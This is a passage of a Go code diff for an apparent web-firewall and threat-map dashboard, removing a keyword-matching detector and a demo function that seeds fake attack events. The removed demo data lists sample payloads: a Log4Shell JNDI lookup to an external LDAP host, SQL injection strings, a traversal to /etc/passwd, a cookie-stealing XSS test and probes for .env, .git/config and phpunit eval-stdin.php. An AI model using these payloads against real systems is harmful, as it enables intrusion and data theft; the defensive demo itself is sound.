-	combined := strings.ToLower(decodedURI + " " + ent.Referer + " " + ent.PostBody)
-
-	for _, sig := range wafSignatures {
-		for _, kw := range sig.keywords {
-			if strings.Contains(combined, strings.ToLower(kw)) {
-				sample := decodedURI
-				if ent.PostBody != "" && strings.Contains(strings.ToLower(ent.PostBody), strings.ToLower(kw)) {
-					sample = "POST Body: " + ent.PostBody
-				}
-				return sig.category, sig.severity, sig.label, fmt.Sprintf("[%s] %s", kw, truncateStr(sample, 160))
-			}
-		}
-	}
-	return "", "", "", ""
+	return
 }
 
-// SimulateAttackDrill seeds realistic global & provincial multi-vector attacks (CC, SQLi, RCE, LFI, Scanner, SSH Brute)
-// so users can immediately preview the animated World + China flyline attack maps and threat response console.
-func (e *Engine) SimulateAttackDrill() int {
-	now := time.Now().Unix()
-	drillVectors := []struct {
-		ip       string
-		cat      string
-		sev      string
-		label    string
-		method   string
-		uri      string
-		snippet  string
-		hits     int64
-		banned   bool
-	}{
-		{"185.220.101.42", "cc_flood", "critical", "CC 应用层高频洪泛", "POST", "/api/v2/checkout/pay", "10s 内突发 680 次请求 (68.0 QPS)", 680, true},
-		{"45.155.205.91", "rce", "critical", "远程命令/代码执行 (RCE)", "POST", "/api/v2/gateway", "[${jndi:ldap://45.155.205.91:1389/Exploit}]", 18, true},
-		{"104.21.56.88", "sqli", "high", "SQL 注入攻击 (SQLi)", "GET", "/products/detail?id=-1%20UNION%20SELECT%201,user(),version()", "[union select] /products/detail?id=-1 UNION SELECT 1,user(),version()", 42, false},
-		{"113.68.91.204", "cc_flood", "critical", "CC 应用层高频洪泛", "GET", "/search?q=cloud", "10s 内突发 410 次请求 (41.0 QPS)", 410, true},
-		{"180.97.88.35", "sqli", "high", "SQL 注入攻击 (SQLi)", "POST", "/api/v1/login", "[' or 1=1] POST Body: {\"username\":\"admin' OR 1=1--\"}", 27, false},
-		{"115.193.112.64", "lfi", "high", "目录穿越与文件包含 (LFI)", "GET", "/download?file=../../../../etc/passwd", "[/etc/passwd] /download?file=../../../../etc/passwd", 19, true},
-		{"171.210.55.120", "xss", "medium", "跨站脚本攻击 (XSS)", "GET", "/comment?msg=%3Cscript%3Ealert(document.cookie)%3C/script%3E", "[<script] /comment?msg=<script>alert(document.cookie)</script>", 14, false},
-		{"58.49.102.77", "scanner", "high", "恶意漏洞扫描器探测", "GET", "/.env", "UA: Mozilla/5.0 (compatible; Nuclei - Open-source project)", 95, true},
-		{"27.193.81.44", "ssh_brute", "high", "SSH 暴力破解攻击", "SSH", "sshd://port:22", "连续猜解 root / ubuntu 账号密码失败 26 次", 26, true},
-		{"101.82.140.19", "sensitive_probe", "medium", "敏感文件与后台探测", "GET", "/.git/config", "[/.git/config] /.git/config", 33, false},
-		{"114.242.66.15", "sensitive_probe", "medium", "敏感文件与后台探测", "GET", "/phpmyadmin/index.php", "[/phpmyadmin] /phpmyadmin/index.php", 21, false},
-		{"157.55.39.201", "rce", "critical", "远程命令/代码执行 (RCE)", "POST", "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php", "[php://input] eval-stdin.php", 12, true},
+func resolveWAFThreshold(sec model.SecurityPolicy) int {
+	if sec.WAFScoreThreshold > 0 {
+		return sec.WAFScoreThreshold
 	}
-
-	rng := rand.New(rand.NewSource(now))
-	sites, _ := e.store.ListSites()
-	siteID := "site_demo_portal"
-	siteName := "www.trace-cloud.cn"
-	if len(sites) > 0 {
-		siteID = sites[0].ID
-		siteName = sites[0].Name
+	switch sec.SensitivityLevel {
+	case "relaxed":
+		return 8
+	case "strict":
+		return 3
+	default:
+		return 5
 	}
-
-	// Override diverse global countries for international vectors so both World Map and China Map look rich & realistic
-	intlOverrides := map[string]enricher.GeoResult{
-		"185.220.101.42": {Country: "德国", Province: "Frankfurt", City: "Frankfurt", ISP: "Hetzhner"},
-		"45.155.205.91":  {Country: "俄罗斯", Province: "Moscow", City: "Moscow", ISP: "Selectel"},
-		"104.21.56.88":   {Country: "美国", Province: "California", City: "San Jose", ISP: "Cloudflare"},
-		"157.55.39.201":  {Country: "新加坡", Province: "Singapore", City: "Singapore", ISP: "DigitalOcean"},
-	}
-
-	for _, v := range drillVectors {
-		geo := e.locator.Lookup(v.ip)
-		if ov, ok := intlOverrides[v.ip]; ok {
-			geo = ov
-		}
-		targetSite := siteID
-		if v.cat == "ssh_brute" {
-			targetSite = "host"
-		}
-		_ = e.store.RecordSecurityEvent(model.SecurityEvent{
-			Timestamp:      now - int64(rng.Intn(1800)),
-			NodeID:         "local",
-			SiteID:         targetSite,
-			SiteName:       siteName,
-			Category:       v.cat,
-			Severity:       v.sev,
-			AttackLabel:    v.label,
-			SourceIP:       v.ip,
-			Country:        geo.Country,
-			Province:       geo.Province,
-			City:           geo.City,
-			ISP:            geo.ISP,
-			Method:         v.method,
-			TargetURI:      v.uri,
-			PayloadSnippet: v.snippet,
-			AutoBanned:     v.banned,
-			HitCount:       v.hits,
-		})
-	}
-	return len(drillVectors)
 }
 
 func truncateStr(s string, maxLen int) string {
@@ -420,9 +787,16 @@ func truncateStr(s string, maxLen int) string {
 	return s[:maxLen] + "..."
 }
 
-func boolLabel(cond bool, t, f string) string {
+func boolStr(cond bool, t, f string) string {
 	if cond {
 		return t
 	}
 	return f
+}
+
+func maxIntVal(a, b int) int {
+	if a > b {
+		return a
+	}
+	return b
 }
